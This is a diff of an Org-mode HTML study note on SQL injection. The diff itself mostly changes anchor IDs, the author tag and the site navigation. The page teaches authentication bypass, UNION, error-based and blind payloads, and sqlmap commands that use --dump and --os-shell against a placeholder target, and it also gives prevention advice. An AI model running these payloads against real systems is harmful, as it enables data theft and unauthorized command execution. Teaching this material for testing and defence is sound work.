@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:23 -->
+<!-- 2026-08-07 Fri 15:46 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>SQL Injection</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,24 +868,24 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgb12e9ee">Impact</a></li>
-<li><a href="#org08587ed">Identification</a></li>
-<li><a href="#orgef0adc5">Examples</a>
+<li><a href="#org10e6372">Impact</a></li>
+<li><a href="#org0a65e90">Identification</a></li>
+<li><a href="#orgd24ab18">Examples</a>
 <ul>
-<li><a href="#orgc445eef">Basic — Authentication Bypass</a></li>
-<li><a href="#org208bd02">Union-Based — Extracting Data from Other Tables</a></li>
-<li><a href="#orgf5e4f48">Error-Based — Extracting Schema via Error Messages</a></li>
-<li><a href="#orgbcfc29f">Blind SQL Injection — No Visible Output</a>
+<li><a href="#org0f7c40c">Basic — Authentication Bypass</a></li>
+<li><a href="#org05846c2">Union-Based — Extracting Data from Other Tables</a></li>
+<li><a href="#org462b0c4">Error-Based — Extracting Schema via Error Messages</a></li>
+<li><a href="#org4b02e00">Blind SQL Injection — No Visible Output</a>
 <ul>
-<li><a href="#org659fbbe">Boolean-Based Blind</a></li>
-<li><a href="#org112c6da">Time-Based Blind</a></li>
+<li><a href="#org802a872">Boolean-Based Blind</a></li>
+<li><a href="#org9b0c21d">Time-Based Blind</a></li>
 </ul>
 </li>
 </ul>
 </li>
-<li><a href="#orga625b8b">Automation with sqlmap</a></li>
-<li><a href="#org87a8c70">Prevention (Defensive)</a></li>
-<li><a href="#org5cb5dee">Tips</a></li>
+<li><a href="#orgad6c649">Automation with sqlmap</a></li>
+<li><a href="#orgd972de9">Prevention (Defensive)</a></li>
+<li><a href="#orgbcceb49">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -924,9 +906,9 @@ Related: <a href="20260611T065328--nosql-injection__cybersecurity_pentesting_tec
          <a href="20260611T064753--web-application-testing-methodology__cybersecurity_pentesting_technique.html">Web Application Testing Methodology</a>
          <a href="20260614T002010--pt1-vulnerability-classification-cheat-sheet__comparison_cybersecurity_pentesting_reference.html">PT1 Vulnerability Classification Cheat Sheet</a>
 </p>
-<div id="outline-container-orgb12e9ee" class="outline-2">
-<h2 id="orgb12e9ee">Impact</h2>
-<div class="outline-text-2" id="text-orgb12e9ee">
+<div id="outline-container-org10e6372" class="outline-2">
+<h2 id="org10e6372">Impact</h2>
+<div class="outline-text-2" id="text-org10e6372">
 <ul class="org-ul">
 <li><b>Data Exposure:</b> Unauthorized access to sensitive information</li>
 <li><b>Authentication Bypass:</b> Logging in without valid credentials
@@ -938,19 +920,19 @@ legitimate users from accessing the database</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org08587ed" class="outline-2">
-<h2 id="org08587ed">Identification</h2>
-<div class="outline-text-2" id="text-org08587ed">
+<div id="outline-container-org0a65e90" class="outline-2">
+<h2 id="org0a65e90">Identification</h2>
+<div class="outline-text-2" id="text-org0a65e90">
 <p>
 Before exploitation — confirm the injection point exists:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_f4d7ed87a94b43b786d60720dda3f25b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_c3998a49f89248cdbda4389dde16e0ff>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f4d7ed87a94b43b786d60720dda3f25b=document.querySelector('button[name=btn_f4d7ed87a94b43b786d60720dda3f25b]');
-copyBtnbtn_f4d7ed87a94b43b786d60720dda3f25b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Single quote often breaks the query and errors, confirming injection\nGET /product?id=1'\nGET /product?id=1'' -- comment out the rest\n\n# Boolean-based comparison — behavior should differ between these two\nGET /product?id=1 AND 1=1\nGET /product?id=1 AND 1=2\n`);copyBtnbtn_f4d7ed87a94b43b786d60720dda3f25b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f4d7ed87a94b43b786d60720dda3f25b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff=document.querySelector('button[name=btn_c3998a49f89248cdbda4389dde16e0ff]');
+copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Single quote often breaks the query and errors, confirming injection\nGET /product?id=1'\nGET /product?id=1'' -- comment out the rest\n\n# Boolean-based comparison — behavior should differ between these two\nGET /product?id=1 AND 1=1\nGET /product?id=1 AND 1=2\n`);copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -971,24 +953,24 @@ parameter is unsanitized and reaches the SQL query directly.
 </p>
 </div>
 </div>
-<div id="outline-container-orgef0adc5" class="outline-2">
-<h2 id="orgef0adc5">Examples</h2>
-<div class="outline-text-2" id="text-orgef0adc5">
+<div id="outline-container-orgd24ab18" class="outline-2">
+<h2 id="orgd24ab18">Examples</h2>
+<div class="outline-text-2" id="text-orgd24ab18">
 </div>
-<div id="outline-container-orgc445eef" class="outline-3">
-<h3 id="orgc445eef">Basic — Authentication Bypass</h3>
-<div class="outline-text-3" id="text-orgc445eef">
+<div id="outline-container-org0f7c40c" class="outline-3">
+<h3 id="org0f7c40c">Basic — Authentication Bypass</h3>
+<div class="outline-text-3" id="text-org0f7c40c">
 <p>
 Consider a login form where a user inputs their username and
 password. The application might construct a SQL query like this:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_6bed8a337ded4bcbb3caec0a44771c52>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_651e2610157440cbb1cbfba791f2b93a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6bed8a337ded4bcbb3caec0a44771c52=document.querySelector('button[name=btn_6bed8a337ded4bcbb3caec0a44771c52]');
-copyBtnbtn_6bed8a337ded4bcbb3caec0a44771c52.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT * FROM users WHERE username = '$username' AND password = '$password'\n`);copyBtnbtn_6bed8a337ded4bcbb3caec0a44771c52.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6bed8a337ded4bcbb3caec0a44771c52.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_651e2610157440cbb1cbfba791f2b93a=document.querySelector('button[name=btn_651e2610157440cbb1cbfba791f2b93a]');
+copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT * FROM users WHERE username = '$username' AND password = '$password'\n`);copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1002,11 +984,11 @@ query becomes:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_66edce5b6c4a4aa1b92270984884e658>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_26bfe3b46abf48709b7c83bb94747d16>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_66edce5b6c4a4aa1b92270984884e658=document.querySelector('button[name=btn_66edce5b6c4a4aa1b92270984884e658]');
-copyBtnbtn_66edce5b6c4a4aa1b92270984884e658.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT * FROM users WHERE username = 'admin' OR '1'='1' AND password = '$password'\n`);copyBtnbtn_66edce5b6c4a4aa1b92270984884e658.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_66edce5b6c4a4aa1b92270984884e658.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16=document.querySelector('button[name=btn_26bfe3b46abf48709b7c83bb94747d16]');
+copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT * FROM users WHERE username = 'admin' OR '1'='1' AND password = '$password'\n`);copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1022,9 +1004,9 @@ matched rows).
 </p>
 </div>
 </div>
-<div id="outline-container-org208bd02" class="outline-3">
-<h3 id="org208bd02">Union-Based — Extracting Data from Other Tables</h3>
-<div class="outline-text-3" id="text-org208bd02">
+<div id="outline-container-org05846c2" class="outline-3">
+<h3 id="org05846c2">Union-Based — Extracting Data from Other Tables</h3>
+<div class="outline-text-3" id="text-org05846c2">
 <p>
 Used to extract data from other tables by appending a <code>UNION
 SELECT</code> to the original query. Requires the column count and data
@@ -1036,11 +1018,11 @@ If the original query is:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_7084e756662646528d44c7b2fe51125d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_2d4dee40647648b4b5a9a450dc7490dc>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_7084e756662646528d44c7b2fe51125d=document.querySelector('button[name=btn_7084e756662646528d44c7b2fe51125d]');
-copyBtnbtn_7084e756662646528d44c7b2fe51125d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = $id\n`);copyBtnbtn_7084e756662646528d44c7b2fe51125d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7084e756662646528d44c7b2fe51125d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc=document.querySelector('button[name=btn_2d4dee40647648b4b5a9a450dc7490dc]');
+copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = $id\n`);copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1053,11 +1035,11 @@ An attacker could inject:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_c2008011f3f6465486f559b00e770856>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_a0e1ffcf36804c71b538aec997d156b0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c2008011f3f6465486f559b00e770856=document.querySelector('button[name=btn_c2008011f3f6465486f559b00e770856]');
-copyBtnbtn_c2008011f3f6465486f559b00e770856.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1 UNION SELECT username, password FROM users\n`);copyBtnbtn_c2008011f3f6465486f559b00e770856.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c2008011f3f6465486f559b00e770856.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0=document.querySelector('button[name=btn_a0e1ffcf36804c71b538aec997d156b0]');
+copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1 UNION SELECT username, password FROM users\n`);copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1070,11 +1052,11 @@ Resulting in:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_6fe3ec374bd1441c9306a6264a168c75>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_f421bccd8dd04fff86e872985da6ee04>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6fe3ec374bd1441c9306a6264a168c75=document.querySelector('button[name=btn_6fe3ec374bd1441c9306a6264a168c75]');
-copyBtnbtn_6fe3ec374bd1441c9306a6264a168c75.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = 1 UNION SELECT username, password FROM users\n`);copyBtnbtn_6fe3ec374bd1441c9306a6264a168c75.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6fe3ec374bd1441c9306a6264a168c75.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f421bccd8dd04fff86e872985da6ee04=document.querySelector('button[name=btn_f421bccd8dd04fff86e872985da6ee04]');
+copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = 1 UNION SELECT username, password FROM users\n`);copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1088,11 +1070,11 @@ same response fields normally used for product name/description.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_5311ab23857e45e58b4c696d6cc2b36d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_12b4892aaad14275ba64109b6ce91521>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_5311ab23857e45e58b4c696d6cc2b36d=document.querySelector('button[name=btn_5311ab23857e45e58b4c696d6cc2b36d]');
-copyBtnbtn_5311ab23857e45e58b4c696d6cc2b36d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# First: determine the number of columns via ORDER BY\nGET /product?id=1 ORDER BY 1--\nGET /product?id=1 ORDER BY 2--\nGET /product?id=1 ORDER BY 3--  # error here = 2 columns in original query\n\n# Then: identify which columns reflect in the response\nGET /product?id=-1 UNION SELECT 'a','b'--\n\n# Finally: extract real data into the reflecting columns\nGET /product?id=-1 UNION SELECT username,password FROM users--\n`);copyBtnbtn_5311ab23857e45e58b4c696d6cc2b36d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5311ab23857e45e58b4c696d6cc2b36d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_12b4892aaad14275ba64109b6ce91521=document.querySelector('button[name=btn_12b4892aaad14275ba64109b6ce91521]');
+copyBtnbtn_12b4892aaad14275ba64109b6ce91521.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# First: determine the number of columns via ORDER BY\nGET /product?id=1 ORDER BY 1--\nGET /product?id=1 ORDER BY 2--\nGET /product?id=1 ORDER BY 3--  # error here = 2 columns in original query\n\n# Then: identify which columns reflect in the response\nGET /product?id=-1 UNION SELECT 'a','b'--\n\n# Finally: extract real data into the reflecting columns\nGET /product?id=-1 UNION SELECT username,password FROM users--\n`);copyBtnbtn_12b4892aaad14275ba64109b6ce91521.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_12b4892aaad14275ba64109b6ce91521.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1110,20 +1092,20 @@ GET /product?id=-1 UNION SELECT username,password FROM users--
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf5e4f48" class="outline-3">
-<h3 id="orgf5e4f48">Error-Based — Extracting Schema via Error Messages</h3>
-<div class="outline-text-3" id="text-orgf5e4f48">
+<div id="outline-container-org462b0c4" class="outline-3">
+<h3 id="org462b0c4">Error-Based — Extracting Schema via Error Messages</h3>
+<div class="outline-text-3" id="text-org462b0c4">
 <p>
 Deliberately triggering a malformed query to leak schema
 information through verbose error messages.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_df81781436494ca2ac2030284042d499>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_89575cd443294cc3884a5b774371a174>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_df81781436494ca2ac2030284042d499=document.querySelector('button[name=btn_df81781436494ca2ac2030284042d499]');
-copyBtnbtn_df81781436494ca2ac2030284042d499.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`' AND (SELECT 0 FROM users WHERE 1=0) --\n`);copyBtnbtn_df81781436494ca2ac2030284042d499.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_df81781436494ca2ac2030284042d499.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_89575cd443294cc3884a5b774371a174=document.querySelector('button[name=btn_89575cd443294cc3884a5b774371a174]');
+copyBtnbtn_89575cd443294cc3884a5b774371a174.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`' AND (SELECT 0 FROM users WHERE 1=0) --\n`);copyBtnbtn_89575cd443294cc3884a5b774371a174.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_89575cd443294cc3884a5b774371a174.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1139,23 +1121,23 @@ blind, one confirmed name at a time.
 </p>
 </div>
 </div>
-<div id="outline-container-orgbcfc29f" class="outline-3">
-<h3 id="orgbcfc29f">Blind SQL Injection — No Visible Output</h3>
-<div class="outline-text-3" id="text-orgbcfc29f">
+<div id="outline-container-org4b02e00" class="outline-3">
+<h3 id="org4b02e00">Blind SQL Injection — No Visible Output</h3>
+<div class="outline-text-3" id="text-org4b02e00">
 <p>
 When the application doesn't reflect query results or errors
 directly, infer data one bit/character at a time.
 </p>
 </div>
-<div id="outline-container-org659fbbe" class="outline-4">
-<h4 id="org659fbbe">Boolean-Based Blind</h4>
-<div class="outline-text-4" id="text-org659fbbe">
+<div id="outline-container-org802a872" class="outline-4">
+<h4 id="org802a872">Boolean-Based Blind</h4>
+<div class="outline-text-4" id="text-org802a872">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_72640acd248542fea5fc40e23bf02650>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_a4abea2ac0a74d81a3dbfe38a350dfc8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_72640acd248542fea5fc40e23bf02650=document.querySelector('button[name=btn_72640acd248542fea5fc40e23bf02650]');
-copyBtnbtn_72640acd248542fea5fc40e23bf02650.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# True condition — page behaves normally\nGET /product?id=1 AND 1=1\n\n# False condition — page behaves differently (missing content, different length)\nGET /product?id=1 AND 1=2\n\n# Extracting data character by character via conditional true/false\nGET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'\n`);copyBtnbtn_72640acd248542fea5fc40e23bf02650.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_72640acd248542fea5fc40e23bf02650.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8=document.querySelector('button[name=btn_a4abea2ac0a74d81a3dbfe38a350dfc8]');
+copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# True condition — page behaves normally\nGET /product?id=1 AND 1=1\n\n# False condition — page behaves differently (missing content, different length)\nGET /product?id=1 AND 1=2\n\n# Extracting data character by character via conditional true/false\nGET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'\n`);copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1171,20 +1153,20 @@ GET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'
 </div></div>
 </div>
 </div>
-<div id="outline-container-org112c6da" class="outline-4">
-<h4 id="org112c6da">Time-Based Blind</h4>
-<div class="outline-text-4" id="text-org112c6da">
+<div id="outline-container-org9b0c21d" class="outline-4">
+<h4 id="org9b0c21d">Time-Based Blind</h4>
+<div class="outline-text-4" id="text-org9b0c21d">
 <p>
 Used when there's no observable difference in response
 content/behavior at all — infer truth via response delay instead.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_5e973c7e5f084017b23cc2e67dff021e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_08c369b205184f729bebf5c874e0f3ca>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_5e973c7e5f084017b23cc2e67dff021e=document.querySelector('button[name=btn_5e973c7e5f084017b23cc2e67dff021e]');
-copyBtnbtn_5e973c7e5f084017b23cc2e67dff021e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`GET /product?id=1 AND IF(1=1, SLEEP(5), 0)\nGET /product?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--  -- PostgreSQL\n`);copyBtnbtn_5e973c7e5f084017b23cc2e67dff021e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5e973c7e5f084017b23cc2e67dff021e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_08c369b205184f729bebf5c874e0f3ca=document.querySelector('button[name=btn_08c369b205184f729bebf5c874e0f3ca]');
+copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`GET /product?id=1 AND IF(1=1, SLEEP(5), 0)\nGET /product?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--  -- PostgreSQL\n`);copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1202,15 +1184,15 @@ becomes essential rather than optional.
 </div>
 </div>
 </div>
-<div id="outline-container-orga625b8b" class="outline-2">
-<h2 id="orga625b8b">Automation with sqlmap</h2>
-<div class="outline-text-2" id="text-orga625b8b">
+<div id="outline-container-orgad6c649" class="outline-2">
+<h2 id="orgad6c649">Automation with sqlmap</h2>
+<div class="outline-text-2" id="text-orgad6c649">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1f88cd171df740ec991f0e959944de12>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_671c2a1caf4b4706abe9ff029bca9f3b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1f88cd171df740ec991f0e959944de12=document.querySelector('button[name=btn_1f88cd171df740ec991f0e959944de12]');
-copyBtnbtn_1f88cd171df740ec991f0e959944de12.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Basic test against a GET parameter\nsqlmap -u \"http://target.com/product?id=1\" --batch\n\n# Test a POST request captured from Burp\nsqlmap -r request.txt --batch\n\n# Once injection is confirmed, enumerate databases/tables/data\nsqlmap -u \"http://target.com/product?id=1\" --dbs\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb --tables\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb -T users --dump\n\n# Attempt OS command execution if DB privileges allow (MySQL: FILE priv, etc.)\nsqlmap -u \"http://target.com/product?id=1\" --os-shell\n`);copyBtnbtn_1f88cd171df740ec991f0e959944de12.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1f88cd171df740ec991f0e959944de12.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b=document.querySelector('button[name=btn_671c2a1caf4b4706abe9ff029bca9f3b]');
+copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Basic test against a GET parameter\nsqlmap -u \"http://target.com/product?id=1\" --batch\n\n# Test a POST request captured from Burp\nsqlmap -r request.txt --batch\n\n# Once injection is confirmed, enumerate databases/tables/data\nsqlmap -u \"http://target.com/product?id=1\" --dbs\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb --tables\nsqlmap -u \"http://target.com/product?id=1\" -D targetdb -T users --dump\n\n# Attempt OS command execution if DB privileges allow (MySQL: FILE priv, etc.)\nsqlmap -u \"http://target.com/product?id=1\" --os-shell\n`);copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_671c2a1caf4b4706abe9ff029bca9f3b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1231,9 +1213,9 @@ sqlmap -u <span style="color: var(--clr-string); background-color: var(--bg-stri
 </div></div>
 </div>
 </div>
-<div id="outline-container-org87a8c70" class="outline-2">
-<h2 id="org87a8c70">Prevention (Defensive)</h2>
-<div class="outline-text-2" id="text-org87a8c70">
+<div id="outline-container-orgd972de9" class="outline-2">
+<h2 id="orgd972de9">Prevention (Defensive)</h2>
+<div class="outline-text-2" id="text-orgd972de9">
 <ul class="org-ul">
 <li><b>Parameterized Queries:</b> Using parameterized queries or prepared
 statements to isolate user input from the SQL query structure —
@@ -1255,9 +1237,9 @@ concatenate input internally rather than parameterizing it too</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org5cb5dee" class="outline-2">
-<h2 id="org5cb5dee">Tips</h2>
-<div class="outline-text-2" id="text-org5cb5dee">
+<div id="outline-container-orgbcceb49" class="outline-2">
+<h2 id="orgbcceb49">Tips</h2>
+<div class="outline-text-2" id="text-orgbcceb49">
 <ul class="org-ul">
 <li>On the exam, always attempt manual confirmation (single quote,
 boolean true/false comparison) before reaching for sqlmap —
@@ -1285,20 +1267,6 @@ the goal</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1306,7 +1274,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
